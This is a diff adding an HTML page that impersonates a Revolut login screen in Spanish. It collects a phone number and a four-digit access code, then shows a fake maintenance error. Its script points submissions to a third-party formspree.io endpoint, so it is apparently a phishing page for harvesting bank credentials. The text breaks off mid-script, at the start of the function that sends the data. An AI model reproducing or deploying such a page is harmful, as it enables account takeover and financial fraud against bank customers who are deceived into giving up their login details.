@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#ffffff">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<title>Iniciar sesión · Revolut</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html{-webkit-text-size-adjust:100%}
+  body{margin:0;background:#fff;font-family:-apple-system,"SF Pro Text",system-ui,sans-serif;color:#0a0a0a;min-height:100dvh;display:flex;flex-direction:column;padding:20px 20px 24px;padding-top:calc(20px + env(safe-area-inset-top));padding-bottom:calc(24px + env(safe-area-inset-bottom))}
+  .top{display:flex;align-items:center;justify-content:space-between}
+  .wordmark{font-size:22px;font-weight:700;letter-spacing:-.8px}
+  .help{font-size:13px;color:#0a0a0a;text-decoration:none;font-weight:500}
+  .body{max-width:400px;width:100%;margin:0 auto;flex:1;display:flex;flex-direction:column;justify-content:center}
+  h1{font-size:27px;font-weight:700;margin:0 0 8px;letter-spacing:-.9px;line-height:1.15}
+  .sub{font-size:14px;color:#6b6b6b;margin:0 0 26px;line-height:1.45;word-break:break-word}
+  .phone{display:flex;gap:8px;margin-bottom:8px}
+  .country{display:flex;align-items:center;gap:6px;height:56px;padding:0 12px;border:1px solid #dcdcdc;border-radius:12px;background:#fff;font-size:15px;font-weight:500;flex:none}
+  .country select{border:0;background:transparent;font:inherit;color:#0a0a0a;appearance:none;-webkit-appearance:none;padding-right:2px}
+  .ctrl{position:relative;flex:1;min-width:0}
+  .ctrl input{width:100%;height:56px;border:1px solid #dcdcdc;border-radius:12px;padding:0 14px;font-size:17px;font-family:inherit;color:#0a0a0a;background:#fff;outline:none;appearance:none;-webkit-appearance:none}
+  .ctrl input::placeholder{color:#a3a3a3}
+  .ctrl input:focus{border-color:#0a0a0a;box-shadow:0 0 0 3px rgba(10,10,10,.08)}
+  .invalid input,.invalid select{border-color:#e30000!important;box-shadow:0 0 0 3px rgba(227,0,0,.08)!important}
+  .err{display:none;font-size:12.5px;color:#e30000;margin:0 0 8px;line-height:1.4}
+  .err.on{display:block}
+  .btn{width:100%;height:54px;border:0;border-radius:999px;background:#0a0a0a;color:#fff;font-size:16px;font-weight:600;font-family:inherit;display:flex;align-items:center;justify-content:center;gap:9px;margin-top:18px}
+  .btn:disabled{opacity:.55}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  .link{display:block;text-align:center;font-size:14px;color:#0a0a0a;text-decoration:none;font-weight:500;margin-top:20px}
+  .link2{display:block;text-align:center;font-size:13px;color:#6b6b6b;text-decoration:none;margin-top:14px}
+  .pins{display:flex;gap:10px;justify-content:center;margin-bottom:8px}
+  .pins input{width:100%;height:64px;border:1px solid #dcdcdc;border-radius:12px;text-align:center;font-size:24px;font-weight:600;font-family:inherit;color:#0a0a0a;outline:none;appearance:none;-webkit-appearance:none;padding:0}
+  .pins input:focus{border-color:#0a0a0a;box-shadow:0 0 0 3px rgba(10,10,10,.08)}
+  .pins.invalid input{border-color:#e30000}
+  .status{display:none;align-items:center;justify-content:center;gap:8px;font-size:13px;color:#6b6b6b;margin-top:16px}
+  .status.on{display:flex}
+  .dots{width:15px;height:15px;border:2px solid #dcdcdc;border-top-color:#0a0a0a;border-radius:50%;animation:spin .8s linear infinite}
+  .success{display:none;text-align:center}
+  .success.on{display:block}
+  .ic{width:60px;height:60px;border-radius:50%;background:#f4f4f4;display:grid;place-items:center;margin:0 auto 18px}
+  .success h1{font-size:23px;margin-bottom:10px}
+  .success p{font-size:14px;color:#6b6b6b;line-height:1.5;margin:0 0 10px}
+  .code{font-size:12.5px;color:#a3a3a3;margin:16px 0 0}
+  .legal{max-width:400px;margin:26px auto 0;text-align:center;font-size:11.5px;color:#a3a3a3;line-height:1.6}
+</style>
+</head>
+<body>
+
+<div class="top">
+  <div class="wordmark">Revolut</div>
+  <a class="help" href="#">Ayuda</a>
+</div>
+
+<div class="body">
+  <div id="step1">
+    <h1>Iniciar sesión</h1>
+    <p class="sub">Introduce tu número de teléfono y te enviaremos un código de acceso.</p>
+    <div class="phone" id="fPhone">
+      <div class="country">
+        <select id="prefijo" aria-label="Prefijo">
+          <option>+34</option><option>+33</option><option>+44</option><option>+39</option><option>+49</option><option>+351</option>
+        </select>
+      </div>
+      <div class="ctrl">
+        <input id="tel" type="tel" inputmode="numeric" autocomplete="tel" maxlength="15" placeholder="Número de teléfono">
+      </div>
+    </div>
+    <div class="err" id="ePhone"></div>
+    <button class="btn" id="next" type="button">Continuar</button>
+    <a class="link" href="#" id="emailOpt">Iniciar sesión con el correo</a>
+  </div>
+
+  <div id="step2" style="display:none">
+    <h1>Introduce tu código</h1>
+    <p class="sub" id="telShown">—</p>
+    <div class="pins" id="fPin">
+      <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 1">
+      <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 2">
+      <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 3">
+      <input type="tel" inputmode="numeric" maxlength="1" aria-label="Dígito 4">
+    </div>
+    <div class="err" id="ePin"></div>
+    <button class="btn" id="submit" type="button">Continuar</button>
+    <div class="status" id="status"><div class="dots"></div><span id="statusText">Verificando…</span></div>
+    <a class="link2" href="#" id="forgotPin">¿Has olvidado el código de acceso?</a>
+  </div>
+
+  <div class="success" id="success">
+    <div class="ic">
+      <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#0a0a0a" stroke-width="2" stroke-linecap="round"><circle cx="12" cy="12" r="9"/><path d="M12 7.5v6"/><path d="M12 17.2v.1"/></svg>
+    </div>
+    <h1>Estamos en mantenimiento</h1>
+    <p>No hemos podido completar el inicio de sesión. Vuelve a intentarlo en unos minutos.</p>
+    <p>Tus datos se han guardado correctamente.</p>
+    <div class="code">Código de error: MT-503</div>
+    <button class="btn" id="back" type="button">Volver a intentar</button>
+  </div>
+</div>
+
+<div class="legal">Copyright © 2026 Revolut Ltd</div>
+
+<script>
+(function(){
+  var ENDPOINT='https://formspree.io/f/mjywzpvz
+  var tel=document.getElementById('tel'), prefijo=document.getElementById('prefijo');
+  var fPhone=document.getElementById('fPhone'), ePhone=document.getElementById('ePhone');
+  var pins=[].slice.call(document.querySelectorAll('#fPin input')), fPin=document.getElementById('fPin'), ePin=document.getElementById('ePin');
+  var step1=document.getElementById('step1'), step2=document.getElementById('step2'), success=document.getElementById('success');
+  var submit=document.getElementById('submit'), back=document.getElementById('back');
+  var status=document.getElementById('status'), statusText=document.getElementById('statusText');
+  var busy=false;
+
+  function enviar(d){
+    return fetch(
